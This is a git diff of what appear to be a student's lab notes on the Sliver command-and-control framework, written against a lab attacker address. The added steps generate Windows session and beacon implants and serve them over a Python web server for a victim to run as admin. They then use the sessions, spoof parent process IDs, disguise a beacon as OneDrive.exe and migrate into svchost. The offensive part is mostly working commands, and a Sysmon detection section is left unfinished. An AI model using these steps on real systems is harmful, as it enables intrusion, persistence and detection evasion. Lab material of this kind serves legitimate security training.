@@ -19,14 +19,13 @@ Task #6 — Process Injection
 
 Task #7 — Reflection
 
-## Task 1 - Working with Sliver
-
-**Installing sliver: **
+## Installing Sliver
 
 ```
-sudo apt install sliver 
+sudo apt install sliver
+sliver-server
+[server] multiplayer
 ```
-
 **NOTE:** IF this fails do the following
 
 1. Go to this [source](https://unix.stackexchange.com/questions/421821/invalid-signature-for-kali-linux-repositories-the-following-signatures-were-i) and create finger print
@@ -35,45 +34,113 @@ sudo apt install sliver
 
 3. Then try the install again (This could take awhile)
 
-Starting sliver
+Check server protocol and port: 
 
 ```
-sliver-server
+jobs
 ```
 
-enable multiplayer once in the sliver server
+Create a new operator: 
 
 ```
-multiplayer
+[server] sliver > new-operator -n <operator_name> -l 192.168.56.50 # kali machine
 ```
 
-**Setting up a new client: **
+## Tasks
 
-Now if you go to another tab and run the Sliver client, it should not be able to connect to the server yet - We need to define a new operator:
+**1 - Creating and Using Impants**
 
-```
-sliver> new-operator -n forsec -l 192.168.56.50 #You can name the operator whatever you want but you what it to be your attacking machine (192.168.56.50)
-```
-
-This will create a save a new client config to a file location in which it will tell you
-
-Now we want to import this client in a new terminal: 
+Generate session implant:
 
 ```
-sliver-client imporant /path/to/forsec_192.168.56.50.cfg
-```
-Now when we run the sliver client it will connect to the team server and you will see a welcome message: 
-
-```
-sliver-client
+sliver > profiles new --mtls 192.168.56.50 --format exe --os windows --arch amd64 windows-session
 ```
 
-Check to make sure you do not have any sessions open: 
+Generate beacon implant:
 
 ```
-sliver> sessions
+sliver > profiles new beacon --mtls 192.168.56.50 --format exe --seconds 5 --jitter 3 --os windows --arch amd64 windows-beacon
 ```
 
-## Task 2 - Creating and Using Implants
+Generate executables:
 
-**Creating a Session Implant**
+```
+sliver > profiles generate --save ~/Public/implant.exe windows-session
+sliver > profiles generate --save ~/Public/beacon1.exe windows-beacon
+```
+
+Start Python Web Server
+
+```
+sudo python3 -m http.server 80
+```
+
+**2 - Deploying Impants**
+
+Move implants to web root:
+
+```
+sudo mkdir /var/www/html/files
+sudo cp ~/Public/*.exe /var/www/html/files
+sudo chmod -R 755 /var/www/html/files/
+```
+
+Download and execute on victim:
+
+Visit `http://192.168.56.50/files/` and run `implant.exe` as admin.
+
+**3 - Interacting with Sessions**
+
+Check for active sessions:
+
+```
+sliver > sessions
+```
+
+Use a session:
+
+```
+sliver > use <session-id>
+```
+
+Run commands on the target system:
+
+```
+whoami
+ifconfig
+ls
+```
+
+**4 - PPID Spoofing**
+
+Find explorer.exe PID:
+
+```
+ps -e explorer.exe
+```
+
+Execute process with spoofed PPID:
+
+```
+execute --ppid <PPID> "C:\Windows\System32\mspaint.exe"
+```
+
+**5 - Sysmon Detection:**
+
+- Have to find notes on this of what was changed in config.xml because I cannot quite remember.
+
+**6 - Process Injection**
+
+Upload beacon implant:
+
+```
+upload ~/Public/beacon.exe "C:\Users\Public\OneDrive.exe"
+```
+
+Migrate and execute:
+
+```
+ps -e Svchost
+migrate -p <pid>
+execute -O -o "C:\Users\Public\OneDrive.exe"
+```
